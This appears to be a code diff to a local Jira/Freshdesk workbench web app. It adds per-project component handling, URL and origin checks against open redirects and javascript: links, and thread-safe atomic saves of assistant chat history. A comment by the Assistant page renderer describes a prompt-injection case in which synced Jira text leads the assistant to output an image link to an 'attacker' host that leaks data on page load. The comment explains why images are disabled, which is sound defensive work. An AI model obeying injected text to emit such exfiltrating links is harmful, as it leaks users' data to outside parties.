@@ -1,8 +1,11 @@
 from __future__ import annotations
 
+import contextlib
 import html
 import json
+import os
 import re
+import tempfile
 import threading
 import uuid
 from html.parser import HTMLParser
@@ -23,6 +26,7 @@ from .issue import (
     IssueError,
     build_create_fields,
     create_issue,
+    current_user_payload,
     fetch_current_user,
     fetch_issue_type_fields,
 )
@@ -210,10 +214,8 @@ def all_items(jira_dir: Path, config: WorkbenchConfig) -> list[dict[str, Any]]:
     (which is Jira-only, see the "Freshdesk as a second source" plan) --
     they're already fully computed at sync time, so no further
     Jira-specific enrichment is needed."""
-    default_project = config.default_project_key()
-    component_field = config.effective_component_field(default_project)
     try:
-        jira_items = load_manifest_items(jira_dir, component_field)
+        jira_items = load_manifest_items(jira_dir, config.component_fields_by_project())
     except ViewError:
         if not config.freshdesk_sources:
             raise
@@ -256,19 +258,11 @@ def item_detail_data(jira_dir: Path, key: str) -> dict[str, Any] | None:
         raise MetadataError(f"local issue file for {key} is invalid")
     shadow = load_shadow(jira_dir, key)
     effective = apply_shadow(issue, shadow) if shadow is not None else issue
-    comments_path = path.parent / "comments.json"
     attachments_path = path.parent / "attachments.json"
-    # comments.json can be either a bare list or Jira's own raw
-    # {"comments": [...], "total": ..., ...} shape depending on how it was
-    # fetched (see sync.py's fetch_issue_comments) -- normalized the same
-    # way view.py's own comments_text already handles both, so callers
-    # always get a plain list.
-    comments_payload = read_json(comments_path) if comments_path.exists() else []
-    comments = (
-        as_list(as_dict(comments_payload).get("comments"))
-        if isinstance(comments_payload, dict)
-        else as_list(comments_payload)
-    )
+    # The effective comment rows, staged adds/edits/deletes included -- the
+    # same list the HTML detail page shows, so the API matches the shadowed
+    # issue fields above instead of the raw synced comments.json.
+    comments = list_comments(jira_dir, key, shadow)
     attachments = as_list(read_json(attachments_path)) if attachments_path.exists() else []
     return {"issue": effective, "comments": comments, "attachments": attachments}
 
@@ -1203,7 +1197,8 @@ def _field_counts_all_sources(
     from .db import field_counts
 
     merged: dict[str, int] = {}
-    for name, count in field_counts(jira_dir, column, **kwargs):
+    # Per project: shadowed items' effective components are re-derived.
+    for name, count in field_counts(jira_dir, column, component_field=config.component_fields_by_project(), **kwargs):
         merged[name] = merged.get(name, 0) + count
     for freshdesk_source in config.freshdesk_sources:
         try:
@@ -1215,9 +1210,24 @@ def _field_counts_all_sources(
     return sorted(merged.items())
 
 
-def _filter_form(jira_dir: Path, config: WorkbenchConfig, query: dict[str, Any], allowed_version_names: set[str]) -> str:
+def _board_projects_all_sources(jira_dir: Path, config: WorkbenchConfig, board: str) -> set[str]:
+    """distinct_projects_for_board, unioned across the default Jira source
+    and every configured Freshdesk source -- a local board can hold Jira
+    issues and Freshdesk tickets together, and scoping the filter options
+    to the Jira source's projects alone would drop "FRESHDESK" (and so
+    every Freshdesk ticket's status/component/assignee) from them."""
     from .db import distinct_projects_for_board
 
+    projects = set(distinct_projects_for_board(jira_dir, board))
+    for freshdesk_source in config.freshdesk_sources:
+        try:
+            projects |= distinct_projects_for_board(jira_dir, board, source_slug=freshdesk_source.slug)
+        except LookupError:
+            continue
+    return projects
+
+
+def _filter_form(jira_dir: Path, config: WorkbenchConfig, query: dict[str, Any], allowed_version_names: set[str]) -> str:
     # Straight SQL GROUP BY counts instead of materializing/JSON-decoding
     # every indexed item to count them in Python -- project/status/
     # component/assignee are all plain promoted columns with no per-request
@@ -1245,7 +1255,7 @@ def _filter_form(jira_dir: Path, config: WorkbenchConfig, query: dict[str, Any],
     if selected_projects_lower:
         scoped_projects = [name for name, _count in project_counts if name.strip().lower() in selected_projects_lower]
     elif board:
-        scoped_projects = sorted(distinct_projects_for_board(jira_dir, board))
+        scoped_projects = sorted(_board_projects_all_sources(jira_dir, config, board))
     else:
         scoped_projects = None
     project_scope = {"projects": scoped_projects} if scoped_projects else {}
@@ -1267,9 +1277,8 @@ def _filter_form(jira_dir: Path, config: WorkbenchConfig, query: dict[str, Any],
     # for counting. Fetches the (project-scoped, so still small) enriched
     # item list instead and counts off that, same computation as before
     # this function moved everything else to SQL.
-    fix_version_component_field = config.effective_component_field(config.default_project_key())
     fix_version_items = filtered_manifest_items(
-        jira_dir, fix_version_component_field, field_filters={"project": scoped_projects} if scoped_projects else None
+        jira_dir, config.component_fields_by_project(), field_filters={"project": scoped_projects} if scoped_projects else None
     )
     # Same policy as the TUI's version picker: archived versions never
     # show, released ones are hidden unless the "show released" toggle is
@@ -1602,6 +1611,28 @@ function jiraWbBulkStatusChanged(select) {
 """
 
 
+def _local_href(value: str | None) -> str | None:
+    """Return ``value`` when it is safe to render as a same-origin link.
+
+    Request-supplied URLs (``flash_href``, ``return_to``) end up in
+    ``href`` attributes; HTML escaping keeps the attribute intact but does
+    nothing about the URL's scheme, so ``javascript:``/``data:`` links
+    would run in the workbench origin on click. Only a local absolute path
+    is accepted: one leading "/" not followed by "/" or "\\" (browsers
+    treat both as protocol-relative), and no whitespace, control
+    characters, or backslashes anywhere (browsers strip tabs/newlines and
+    fold "\\" into "/" before parsing, which could turn "/\\t/evil" into
+    "//evil"). Anything else yields None.
+    """
+    if not value or not value.startswith("/"):
+        return None
+    if len(value) > 1 and value[1] in "/\\":
+        return None
+    if any(ch <= " " or ch == "\x7f" or ch == "\\" for ch in value):
+        return None
+    return value
+
+
 def render_items_page(
     items: list[dict[str, Any]],
     total: int,
@@ -1839,16 +1870,25 @@ def render_items_page(
     # this page would otherwise use. Deliberately doesn't combine with
     # swimlane grouping -- picking a swimlane already means "I want that
     # grouping instead", not stacked on top of this one.
+    # Only a cached Jira board (kind "jira", with an id) qualifies: drops
+    # and scoped creation move issues through Jira's board API, which a
+    # locally-defined board has no counterpart in.
     board_scope_value = query.get("board_scope") or ""
-    sections_mode = (
-        bool(board_value) and board_value != MODIFIED_BOARD_NAME and not board_scope_value and swimlane_mode == "none"
-    )
+    board_entry = None
+    if board_value and board_value != MODIFIED_BOARD_NAME and not board_scope_value and swimlane_mode == "none":
+        board_entry = next(
+            (
+                b
+                for b in load_cached_boards(jira_dir)
+                if str(b.get("name") or "") == board_value and b.get("kind") == "jira" and b.get("id") is not None
+            ),
+            None,
+        )
+    sections_mode = board_entry is not None
     section_order: dict[str, list[str]] = {"active": [], "backlog": []}
-    if sections_mode:
-        board_entry = next((b for b in load_cached_boards(jira_dir) if str(b.get("name") or "") == board_value), None)
-        if board_entry:
-            section_order["backlog"] = [k for k in (board_entry.get("backlogKeys") or []) if isinstance(k, str)]
-            section_order["active"] = [k for k in (board_entry.get("boardKeys") or []) if isinstance(k, str)]
+    if board_entry is not None:
+        section_order["backlog"] = [k for k in (board_entry.get("backlogKeys") or []) if isinstance(k, str)]
+        section_order["active"] = [k for k in (board_entry.get("boardKeys") or []) if isinstance(k, str)]
 
     def item_scope(item: dict[str, Any]) -> str:
         # "backlog" only if this board's cache actually says so -- an item
@@ -2144,8 +2184,9 @@ def render_items_page(
     if flash:
         kind = flash_kind or "success"
         message_html = html.escape(flash)
-        if flash_href:
-            message_html = f'<a href="{html.escape(flash_href)}">{message_html}</a>'
+        safe_flash_href = _local_href(flash_href)
+        if safe_flash_href:
+            message_html = f'<a href="{html.escape(safe_flash_href)}">{message_html}</a>'
         flash_banner = f'<p class="flash flash-{html.escape(kind)}">{message_html}</p>'
     # Counts every locally modified issue, not just whatever's currently
     # filtered/visible -- "is there anything anywhere that needs pushing"
@@ -2211,14 +2252,33 @@ def _require_same_origin(request: Request) -> None:
     (normal form POSTs do) -- absent both, this lets the request through
     rather than blocking it, since this is defense-in-depth, not a real
     auth boundary, in a tool with no login system at all."""
-    host = request.url.hostname
+    expected = _url_origin(str(request.url))
     for header_name in ("origin", "referer"):
         value = request.headers.get(header_name)
         if not value:
             continue
-        origin_host = urlparse(value).hostname
-        if origin_host and origin_host != host:
+        # A present but opaque/unparseable value (e.g. ``Origin: null`` from
+        # a sandboxed iframe) cannot be proven same-origin, so reject it.
+        if expected is None or _url_origin(value) != expected:
             raise HTTPException(status_code=403, detail="cross-origin write request rejected")
+
+
+_DEFAULT_PORTS = {"http": 80, "https": 443}
+
+
+def _url_origin(value: str) -> tuple[str, str, int] | None:
+    """Return the (scheme, host, effective port) origin of ``value``, or
+    None when it has no parseable http(s) origin."""
+    try:
+        parsed = urlparse(value.strip())
+        scheme = parsed.scheme.lower()
+        host = (parsed.hostname or "").lower()
+        port = parsed.port
+    except ValueError:
+        return None
+    if scheme not in _DEFAULT_PORTS or not host:
+        return None
+    return scheme, host, port if port is not None else _DEFAULT_PORTS[scheme]
 
 
 _MULTI_VALUE_ONLY_FIELD = "labels"
@@ -3363,7 +3423,7 @@ def _status_pill_form_html(
     status_options = _project_scoped_options(project_scoped_items, "status")
     if current_status and current_status not in status_options:
         status_options = [current_status, *status_options]
-    categories = observed_status_category_map(jira_dir)
+    categories = observed_status_category_map(jira_dir, issue_project_key(issue))
     done_statuses = [status for status in status_options if categories.get(status) == "done"]
     # A leading "" entry (rendered as "(none)" by the shared template
     # renderer's own empty-label fallback) lets a status transition to
@@ -3730,7 +3790,9 @@ def render_item_detail_page(
             f'<ul class="detail-children">{linked_freshdesk_rows}</ul></div>'
         )
 
-    description_value = display_name(fields.get("description")) if "description" not in editable_fields else ""
+    # description_plain, not display_name: an ADF dict would otherwise be
+    # serialized to raw JSON on a read-only project's Detail page.
+    description_value = description_plain if "description" not in editable_fields else ""
     description_html = (
         _field_editor_html(
             jira_dir,
@@ -4883,7 +4945,19 @@ def render_meta_section_page(
 # like a raw HTML/script tag (unlikely from a local CLI's own output, but
 # this still renders straight into a browser) -- such text is escaped and
 # shown literally instead of being interpreted as markup.
-_ANSWER_MARKDOWN = MarkdownIt("commonmark", {"html": False})
+#
+# Images are disabled too: the answer is untrusted (the engine reads
+# synced Jira text, which can carry a prompt injection), and an
+# ![x](https://attacker/?d=...) image would make the browser fetch an
+# attacker URL with no click at all. With the rule off, that syntax renders
+# as a plain "!" plus an ordinary link the user has to choose to follow.
+# ASSISTANT_PAGE_CSP backs this up at the browser level.
+_ANSWER_MARKDOWN = MarkdownIt("commonmark", {"html": False}).disable("image")
+
+# Sent only with the Assistant page: it has no images of its own, so it can
+# refuse every non-same-origin image. Not applied site-wide because other
+# pages show assignee avatars served from Jira's own avatar hosts.
+ASSISTANT_PAGE_CSP = "img-src 'self'"
 
 
 def _render_assistant_answer(text: str) -> str:
@@ -4928,22 +5002,46 @@ def _load_assistant_conversations(jira_dir: Path) -> dict[str, dict[str, Any]]:
     return restored
 
 
-def _save_assistant_conversations(jira_dir: Path, conversations: dict[str, dict[str, Any]]) -> None:
+def _save_assistant_conversations(
+    jira_dir: Path, conversations: dict[str, dict[str, Any]], lock: threading.Lock
+) -> None:
     # Rewrites the whole (small -- this is exploratory Q&A history, not a
-    # growing production dataset) file each time, same "just rewrite it"
-    # pattern metadata.py's own write_board_settings already uses for its
-    # similarly small local-only JSON file. Only the settled fields are
-    # written -- see _load_assistant_conversations' own docstring for why
-    # "status"/"steps"/"error" are deliberately left out.
-    persisted = {
-        conversation_id: {
-            "engine": value["engine"],
-            "turns": value["turns"],
-            "engine_session_id": value.get("engine_session_id"),
+    # growing production dataset) file each time. Only the settled fields
+    # are written -- see _load_assistant_conversations' own docstring for
+    # why "status"/"steps"/"error" are deliberately left out.
+    #
+    # `lock` is the same lock post_assistant holds while inserting a new
+    # conversation: several background threads can finish at once, and a
+    # request thread can insert while one of them saves, so the snapshot
+    # (iterating the shared dict) and the write are both done under it.
+    with lock:
+        persisted = {
+            conversation_id: {
+                "engine": value["engine"],
+                "turns": value["turns"],
+                "engine_session_id": value.get("engine_session_id"),
+            }
+            for conversation_id, value in conversations.items()
         }
-        for conversation_id, value in conversations.items()
-    }
-    write_json(_assistant_conversations_path(jira_dir), persisted)
+        _write_json_atomically(_assistant_conversations_path(jira_dir), persisted)
+
+
+def _write_json_atomically(path: Path, value: Any) -> None:
+    # Writes to a temp file in the same directory and os.replace()s it
+    # over the target, so a failed or interrupted write leaves the previous
+    # file intact instead of a truncated one. Kept local to the assistant
+    # history: sync.write_json's own (non-atomic) behaviour is tracked
+    # separately.
+    path.parent.mkdir(parents=True, exist_ok=True)
+    fd, tmp_name = tempfile.mkstemp(dir=path.parent, prefix=f".{path.name}.", suffix=".tmp")
+    try:
+        with os.fdopen(fd, "w", encoding="utf-8") as handle:
+            handle.write(json.dumps(value, indent=2, sort_keys=True) + "\n")
+        os.replace(tmp_name, path)
+    except BaseException:
+        with contextlib.suppress(OSError):
+            os.unlink(tmp_name)
+        raise
 
 
 def _assistant_poll_script(conversation_id: str) -> str:
@@ -5109,11 +5207,14 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
     # "answer":...}, ...] (completed turns, including this one once
     # status=="done"), "engine_session_id": str | None (for the *next*
     # turn's --resume), "error": str | None}. Mutated from both a
-    # request-handling thread and the background thread post_assistant
-    # starts -- left unguarded by an explicit lock; the individual dict/
-    # list operations involved (key assignment, list.append) are atomic
-    # enough under the GIL for this single-local-user tool.
+    # request-handling thread and the background threads post_assistant
+    # starts: inserting a conversation and saving the history (which
+    # iterates the dict) both hold _assistant_conversations_lock, so a save
+    # never sees the dict change size mid-iteration and two finishing turns
+    # never interleave their writes. Per-entry updates (key assignment,
+    # list.append) stay unguarded -- atomic enough under the GIL.
     _assistant_conversations: dict[str, dict[str, Any]] = _load_assistant_conversations(jira_dir)
+    _assistant_conversations_lock = threading.Lock()
 
     @app.get("/api/items")
     def list_items(
@@ -5303,7 +5404,8 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # Freshdesk source to show instead.
         if not (jira_dir / "manifest.json").exists() and not config.freshdesk_sources:
             return page("<h1>Jira Workbench</h1><p>No manifest found. Run <code>jira-wb sync</code>.</p>")
-        component_field = config.effective_component_field(config.default_project_key())
+        # Per project: the index and the items it yields span every project.
+        component_fields = config.component_fields_by_project()
         from .db import count_items, reindex_items
 
         if count_items(jira_dir) == 0:
@@ -5317,7 +5419,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
             # real, already-synced data manifest.json says exists.
             # Self-heals here instead: one slow request rebuilds it, every
             # request after this one hits the normal fast path.
-            reindex_items(jira_dir, component_field)
+            reindex_items(jira_dir, component_fields)
         # filtered_manifest_items pushes the SQL-native fields (not
         # fixVersion -- see its own docstring) plus board membership down
         # into a WHERE clause as a safe-superset narrowing (db.list_items);
@@ -5362,7 +5464,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
             # Freshdesk items never carry a shadow (no edit pipeline exists
             # for them yet), so modified_only naturally excludes them below
             # without needing to skip merging them in here.
-            narrowed = filtered_manifest_items(jira_dir, component_field, field_filters=sql_field_filters)
+            narrowed = filtered_manifest_items(jira_dir, component_fields, field_filters=sql_field_filters)
             narrowed += _freshdesk_indexed_items(jira_dir, config)
             archived_names, archived_component_names_by_project = _archived_by_project(narrowed)
             filtered = filter_items(
@@ -5378,7 +5480,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
             )
         else:
             narrowed = filtered_manifest_items(
-                jira_dir, component_field, field_filters=sql_field_filters, board=board or None
+                jira_dir, component_fields, field_filters=sql_field_filters, board=board or None
             )
             # An explicit board filters Freshdesk items out on their own
             # (they always have an empty boards list, see
@@ -5726,16 +5828,23 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                 priority=priority_value or None,
                 fix_version=version_value or None,
                 labels=label_values or None,
-                assignee=user_payload(jira_dir, assignee_value) if assignee_value else None,
+                assignee=user_payload(jira_dir, assignee_value, project=project) if assignee_value else None,
                 create_fields=create_fields,
-                reporter=user_payload(jira_dir, reporter) if reporter.strip() else None,
+                # The form defaults the reporter to the current user's
+                # display name; resolve that to their real accountId even
+                # when they never appear on a synced issue.
+                reporter=(current_user_payload(client, reporter) or user_payload(jira_dir, reporter, project=project))
+                if reporter.strip()
+                else None,
             )
             key = create_issue(client, fields)
         except (MetadataError, IssueError, ShadowError) as exc:
             return back_to_form(str(exc))
 
         try:
-            refresh_local_issue_after_push(jira_dir, key, client, component_field)
+            refresh_local_issue_after_push(
+                jira_dir, key, client, component_field, index_component_fields=config.component_fields_by_project()
+            )
         except ShadowError as exc:
             query_string = urlencode({"flash": f"created but local refresh failed: {exc}", "flash_kind": "error"})
             return RedirectResponse(url=f"/items/{key}?{query_string}", status_code=303)
@@ -5774,6 +5883,8 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # silently failed, so that case (and a failed scope_move above)
         # gets a clickable warning banner pointing at the issue instead of
         # a plain success message.
+        # return_to is request-supplied; only a local path may become the redirect target.
+        return_to = _local_href(return_to) or ""
         if scope_move_error:
             params = {"flash": f"{key} {scope_move_error}", "flash_kind": "warning", "flash_href": f"/items/{key}"}
         elif return_to and not _list_url_matches_item(jira_dir, config, return_to, key):
@@ -5803,7 +5914,9 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # stays as-is for the Detail page's "Local diff" and the CLI) --
         # a unified diff of pretty-printed JSON is right for a terminal,
         # not a browser reader looking at a one-word field change.
-        return_to_value = return_to or "/"
+        # The "Back to items" link renders this request-supplied URL as an
+        # href, so it gets the same local-path check as flash links.
+        return_to_value = _local_href(return_to) or "/"
         keys = sorted(modified_issue_keys(jira_dir))
         sections = []
         for key in keys:
@@ -5872,7 +5985,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # when the edit came from Detail itself but wrongly yanks the user
         # off the list into "view mode" after a list-row edit.
         query_string = urlencode({"flash": flash, "flash_kind": flash_kind})
-        target = return_to or f"/items/{key}"
+        target = _local_href(return_to) or f"/items/{key}"
         separator = "&" if "?" in target else "?"
         return RedirectResponse(url=f"{target}{separator}{query_string}", status_code=303)
 
@@ -5904,8 +6017,8 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
     def post_item_status(
         key: str, status: str = Form(...), resolution: str = Form(""), return_to: str = Form("")
     ) -> RedirectResponse:
-        _require_synced(key)
-        categories = observed_status_category_map(jira_dir)
+        detail = _require_synced(key)
+        categories = observed_status_category_map(jira_dir, issue_project_key(detail["issue"]))
         effective_resolution = resolution.strip() if categories.get(status) == "done" else ""
         try:
             set_field(jira_dir, key, "status", status)
@@ -5928,7 +6041,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # originates from the Items list, so that's the sensible home
         # instead of a single item's own Detail page.
         query_string = urlencode({"flash": flash, "flash_kind": flash_kind})
-        target = return_to or "/"
+        target = _local_href(return_to) or "/"
         separator = "&" if "?" in target else "?"
         return RedirectResponse(url=f"{target}{separator}{query_string}", status_code=303)
 
@@ -5985,7 +6098,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                 continue
             try:
                 if bulk_field == "status":
-                    categories = observed_status_category_map(jira_dir)
+                    categories = observed_status_category_map(jira_dir, project)
                     effective_resolution = resolution.strip() if categories.get(selected_values[0]) == "done" else ""
                     set_field(jira_dir, key, "status", selected_values[0])
                     set_status_change(jira_dir, key, resolution=effective_resolution or None)
@@ -6042,9 +6155,9 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
     @app.post("/items/{key}/board-position", dependencies=[Depends(_require_same_origin)])
     def post_item_board_position(
         key: str,
-        project: str = Form(...),
         board: str = Form(...),
         target_scope: str = Form(...),
+        project: str = Form(""),
         before_key: str = Form(""),
         after_key: str = Form(""),
     ) -> dict[str, Any]:
@@ -6054,7 +6167,13 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # (post_new_issue) calls the same underlying metadata.py functions
         # directly rather than this route, since it already has a live
         # client open from creating the issue.
-        _require_synced(key)
+        # The project comes from the synced issue, never from the form: the
+        # move/rank calls act on ``key``, so the read-only guard and board
+        # lookup must be evaluated against ``key``'s own project.
+        submitted_project = project.strip()
+        project = issue_project_key(_require_synced(key)["issue"])
+        if submitted_project and submitted_project != project:
+            return {"ok": False, "error": f"{key} belongs to project {project}, not {submitted_project}"}
         board_entry = _find_board_entry(jira_dir, project, board)
         if board_entry is None:
             return {"ok": False, "error": f"board {board!r} not found for project {project}"}
@@ -6070,6 +6189,9 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                     move_issue_to_backlog(client, board_id, key)
                 else:
                     move_issue_to_board(client, board_id, key)
+        except Exception as exc:  # noqa: BLE001 -- surfaced to the caller as JSON, not raised
+            return {"ok": False, "error": str(exc)}
+        try:
             if before_key or after_key:
                 rank_field_id = cached_rank_field_id(client)
                 if rank_field_id and before_key:
@@ -6086,7 +6208,21 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                 after_key=after_key or None,
             )
         except Exception as exc:  # noqa: BLE001 -- surfaced to the caller as JSON, not raised
-            return {"ok": False, "error": str(exc)}
+            if target_scope == current_scope:
+                return {"ok": False, "error": str(exc)}
+            # Jira already moved the issue to the other scope; record that
+            # (position unknown, so appended) before reporting the failed
+            # rank, or the reload shows it back in its old section.
+            scope_label = "backlog" if target_scope == "backlog" else "board"
+            try:
+                _patch_board_order(jira_dir, project, board, key, target_scope=target_scope, before_key=None)
+            except Exception as patch_exc:  # noqa: BLE001
+                return {
+                    "ok": False,
+                    "error": f"{key} was moved to the {scope_label}, but ranking failed: {exc}; "
+                    f"updating the local board cache also failed: {patch_exc}",
+                }
+            return {"ok": False, "error": f"{key} was moved to the {scope_label}, but ranking failed: {exc}"}
         return {"ok": True}
 
     @app.post("/items/{key}/comments", dependencies=[Depends(_require_same_origin)])
@@ -6149,7 +6285,13 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # safety (still touches only this one key when it has no parent
         # dependency on another unpushed shadow) that the TUI's own
         # action_push doesn't bother with today.
-        result = push_shadows(jira_dir, [key], client, component_field=component_field)
+        result = push_shadows(
+            jira_dir,
+            [key],
+            client,
+            component_field=component_field,
+            index_component_fields=config.component_fields_by_project(),
+        )
         if result.failed:
             error = result.errors[0] if result.errors else "push failed"
             return _redirect_to_item(key, flash=error, flash_kind="error")
@@ -6167,7 +6309,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         # since api_client_from_config/push_shadows are project-scoped
         # (one live Jira client per project, unlike a single-item push
         # which already knows its one project).
-        target = return_to or "/"
+        target = _local_href(return_to) or "/"
         separator = "&" if "?" in target else "?"
 
         def redirect(message: str, kind: str) -> RedirectResponse:
@@ -6196,7 +6338,13 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                 errors.append(str(exc))
                 continue
             component_field = config.effective_component_field(project) or "components"
-            result = push_shadows(jira_dir, keys, client, component_field=component_field)
+            result = push_shadows(
+                jira_dir,
+                keys,
+                client,
+                component_field=component_field,
+                index_component_fields=config.component_fields_by_project(),
+            )
             pushed += result.pushed
             blocked += result.blocked
             failed += result.failed
@@ -6527,6 +6675,7 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                 config.jira_email,
                 config.jira_api_token,
                 component_field,
+                index_component_fields=config.component_fields_by_project(),
             )
         except ShadowError as exc:
             return _redirect_to_meta_section("labels", project, flash=str(exc), flash_kind="error")
@@ -6538,7 +6687,15 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         component_field = config.effective_component_field(project)
         try:
             result = bulk_edit_label(
-                jira_dir, label, None, project, config.jira_url, config.jira_email, config.jira_api_token, component_field
+                jira_dir,
+                label,
+                None,
+                project,
+                config.jira_url,
+                config.jira_email,
+                config.jira_api_token,
+                component_field,
+                index_component_fields=config.component_fields_by_project(),
             )
         except ShadowError as exc:
             return _redirect_to_meta_section("labels", project, flash=str(exc), flash_kind="error")
@@ -6546,7 +6703,10 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
         return _redirect_to_meta_section("labels", project, flash=flash, flash_kind=flash_kind)
 
     @app.get("/assistant", response_class=HTMLResponse)
-    def assistant_page(conversation: str | None = None, flash: str | None = None, flash_kind: str | None = None) -> str:
+    def assistant_page(
+        response: Response, conversation: str | None = None, flash: str | None = None, flash_kind: str | None = None
+    ) -> str:
+        response.headers["Content-Security-Policy"] = ASSISTANT_PAGE_CSP
         stored = _assistant_conversations.get(conversation) if conversation else None
         return render_assistant_page(
             conversation if stored else None, stored, flash=flash, flash_kind=flash_kind
@@ -6595,10 +6755,15 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
             "status": "running",
             "steps": [],
             "turns": prior_turns,
-            "engine_session_id": None,
+            # Starts as the session being resumed (if any), not None: a
+            # failed resumed turn must keep pointing at that session, or the
+            # next question on this conversation would silently start a
+            # fresh engine session and lose the earlier context.
+            "engine_session_id": resume_id,
             "error": None,
         }
-        _assistant_conversations[new_conversation_id] = entry
+        with _assistant_conversations_lock:
+            _assistant_conversations[new_conversation_id] = entry
 
         def on_step(step: str) -> None:
             entry["steps"].append(step)
@@ -6613,12 +6778,12 @@ def create_app(jira_dir: Path, config: WorkbenchConfig, config_path: Path | None
                     entry["error"] = result.error
                 else:
                     entry["turns"] = [*entry["turns"], {"question": question, "answer": result.answer}]
-                    entry["engine_session_id"] = result.session_id
+                    entry["engine_session_id"] = result.session_id or resume_id
             except Exception as exc:  # noqa: BLE001 -- reported on the page, not raised in a daemon thread
                 entry["error"] = f"assistant failed: {exc}"
             finally:
                 entry["status"] = "done"
-                _save_assistant_conversations(jira_dir, _assistant_conversations)
+                _save_assistant_conversations(jira_dir, _assistant_conversations, _assistant_conversations_lock)
 
         threading.Thread(target=run, daemon=True).start()
         return RedirectResponse(url=f"/assistant?{urlencode({'conversation': new_conversation_id})}", status_code=303)
